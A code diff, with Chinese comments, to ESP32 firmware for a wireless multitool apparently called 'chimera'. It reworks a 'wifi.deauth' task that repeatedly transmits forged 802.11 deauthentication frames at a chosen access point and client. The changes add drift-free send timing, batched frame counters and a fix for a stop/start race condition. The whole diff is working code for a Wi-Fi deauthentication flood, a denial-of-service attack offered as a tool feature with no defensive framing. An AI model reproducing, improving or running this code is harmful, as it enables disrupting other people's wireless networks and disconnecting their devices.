@@ -78,6 +78,32 @@ static void build_deauth(uint8_t f[26], const uint8_t bssid[6], const uint8_t da
     f[25] = 0x00;
 }
 
+/* 按绝对截止时间休眠：不把每轮发送耗时累积成节拍漂移（min 1ms 粒度，1000Hz tick） */
+static void delay_until_us(int64_t deadline_us)
+{
+    int64_t remain = deadline_us - esp_timer_get_time();
+    if (remain <= 0) {
+        return;
+    }
+    uint32_t ms = (uint32_t)((remain + 999) / 1000);
+    vTaskDelay(pdMS_TO_TICKS(ms));
+}
+
+/* 帧计数在本地累积，每秒一次性并入状态，避免每帧进出临界区 */
+static void stats_flush(uint32_t *ok, uint32_t *fail, int8_t *last_err)
+{
+    portENTER_CRITICAL(&s_lock);
+    s_st.sent += *ok;
+    s_st.failed += *fail;
+    if (*last_err != 0) {
+        s_st.last_err = *last_err;
+    }
+    *ok = 0;
+    *fail = 0;
+    *last_err = 0;
+    portEXIT_CRITICAL(&s_lock);
+}
+
 static void deauth_task(void *arg)
 {
     (void)arg;
@@ -101,18 +127,23 @@ static void deauth_task(void *arg)
     uint8_t frame[26];
     build_deauth(frame, s_bssid, s_client, sc.deauth_reason);
 
-    int64_t end_us = s_secs ? (esp_timer_get_time() + (int64_t)s_secs * 1000000LL) : 0;
-    int64_t next_stat_us = esp_timer_get_time() + 1000000LL;
+    const int64_t interval_us = (int64_t)interval * 1000LL;
+    int64_t start_us = esp_timer_get_time();
+    int64_t end_us = s_secs ? (start_us + (int64_t)s_secs * 1000000LL) : 0;
+    int64_t next_stat_us = start_us + 1000000LL;
+    int64_t next_tx_us = start_us;
+    uint32_t ok = 0, fail = 0;
+    int8_t last_err = 0;
     bool logged_err = false;
 
     while (!s_cancel && band_ok && (end_us == 0 || esp_timer_get_time() < end_us)) {
         for (int i = 0; i < burst; i++) {
             err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), true);
             if (err == ESP_OK) {
-                s_st.sent++;
+                ok++;
             } else {
-                s_st.failed++;
-                s_st.last_err = (int8_t)err;
+                fail++;
+                last_err = (int8_t)err;
                 if (!logged_err) {
                     ESP_LOGW(TAG, "80211_tx failed: %s (frame may be rejected by driver/IDF)",
                              esp_err_to_name(err));
@@ -122,26 +153,54 @@ static void deauth_task(void *arg)
         }
         int64_t now = esp_timer_get_time();
         if (now >= next_stat_us) {
+            stats_flush(&ok, &fail, &last_err);
+            uint32_t sent_total, failed_total;
+            portENTER_CRITICAL(&s_lock);
+            sent_total = s_st.sent;
+            failed_total = s_st.failed;
+            portEXIT_CRITICAL(&s_lock);
             next_stat_us = now + 1000000LL;
             printf("EVT:deauth.stat:{\"sent\":%lu,\"failed\":%lu}\n",
-                   (unsigned long)s_st.sent, (unsigned long)s_st.failed);
+                   (unsigned long)sent_total, (unsigned long)failed_total);
         }
-        vTaskDelay(pdMS_TO_TICKS(interval > 0 ? interval : 1));
+        /* 固定节拍：下一轮在 interval 后；若本轮发送已经超时，则从现在重新计时，不追帧突发 */
+        now = esp_timer_get_time();
+        next_tx_us += interval_us;
+        if (next_tx_us <= now) {
+            next_tx_us = now + interval_us;
+        }
+        if (end_us != 0 && next_tx_us >= end_us) {
+            break;
+        }
+        delay_until_us(next_tx_us);
     }
 
+    stats_flush(&ok, &fail, &last_err);
+
+    bool cancelled = s_cancel;
     /* 恢复默认 SoftAP（切回 2.4G + 设置里的 AP 信道） */
     if (s_band != 0 || s_channel != 0) {
         (void)radio_core_restore_default_ap();
     }
 
+    /*
+     * 退出顺序（修 v0.9.0 的 stop/start 竞争）：先让任务只看自己的退出状态，
+     * 在仍持有 busy 时清 cancel，再释放射频锁，最后才清 busy。
+     * 旧实现先清 busy 再写 s_cancel/s_task，紧接着启动的新任务会被旧任务清掉 cancel
+     * 甚至清掉新的任务句柄。现在旧任务在 s_busy=false 之后再也不会碰共享状态。
+     */
+    portENTER_CRITICAL(&s_lock);
     s_st.running = false;
     s_st.done = true;
-    printf("EVT:task.state:{\"tool\":\"wifi.deauth\",\"state\":\"%s\"}\n",
-           s_cancel ? "cancelled" : "done");
-    chimera_radio_release("wifi.deauth");
-    s_busy = false;
     s_cancel = false;
+    portEXIT_CRITICAL(&s_lock);
+    printf("EVT:task.state:{\"tool\":\"wifi.deauth\",\"state\":\"%s\"}\n",
+           cancelled ? "cancelled" : "done");
+    chimera_radio_release("wifi.deauth");
+    portENTER_CRITICAL(&s_lock);
+    s_busy = false;
     s_task = NULL;
+    portEXIT_CRITICAL(&s_lock);
     vTaskDelete(NULL);
 }
 
@@ -207,9 +266,13 @@ static esp_err_t deauth_run(int argc, char **argv)
         return ESP_ERR_INVALID_STATE;
     }
 
+    portENTER_CRITICAL(&s_lock);
+    if (s_busy) {
+        portEXIT_CRITICAL(&s_lock);
+        return ESP_ERR_INVALID_STATE;
+    }
     s_busy = true;
     s_cancel = false;
-    portENTER_CRITICAL(&s_lock);
     s_st.running = true;
     s_st.done = false;
     s_st.sent = 0;
@@ -218,8 +281,10 @@ static esp_err_t deauth_run(int argc, char **argv)
     portEXIT_CRITICAL(&s_lock);
 
     if (xTaskCreate(deauth_task, "deauth", DEAUTH_TASK_STACK, NULL, DEAUTH_TASK_PRIO, &s_task) != pdPASS) {
+        portENTER_CRITICAL(&s_lock);
         s_busy = false;
         s_st.running = false;
+        portEXIT_CRITICAL(&s_lock);
         chimera_radio_release("wifi.deauth");
         return ESP_ERR_NO_MEM;
     }
